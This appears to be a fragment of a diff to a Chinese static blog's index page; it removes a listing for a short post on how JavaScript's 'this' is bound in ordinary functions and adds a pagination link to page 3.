     <a href="/2026/05/10/TS%E5%9F%BA%E7%A1%80/" class="go-post">阅读全文</a>
-</div>
-
-<div class="post">
-    <a href="/2026/05/08/this/">
-        <h2 class="post-title">this处理</h2>
-    </a>
-    <div class="category-and-date">
-        
-        <span class="date">
-            <span class="icon">
-                <i class="fa-solid fa-calendar fa-fw"></i>
-            </span>
-            2026/5/8
-        </span>
-        
-        
-    </div>
-    <div class="description">
-        <div class="content" v-pre>
-            
-            <h4 id="普通函数"><a href="#普通函数" class="headerlink" title="普通函数"></a>普通函数</h4><p>普通函数的this由调用方式决定，谁调用那么this就指向谁</p>
-<p>没有明确调用者时，非严格模式this的值为<code>window</code>，严格模式下独立调用的函数的this为<code>undefined</code></p>
-            
-        </div>
-    </div>
-    <div class="post-tags">
-        
-        <span class="icon">
-            <i class="fa-solid fa-tags fa-fw"></i>
-        </span>
-        
-        
-        
-        <span class="tag">
-            
-            <a href="/tags/JavaScript/" style="color: #ff7d73">JavaScript</a>
-        </span>
-        
-    </div>
-    <a href="/2026/05/08/this/" class="go-post">阅读全文</a>
 </div>
 
 
@@ -1103,6 +709,10 @@ if __name__ == &quot;__main__&quot;:
         2
     </a>
     
+    
+    <a class="page-num" href="/page/3">
+        3
+    </a>
     
     
     
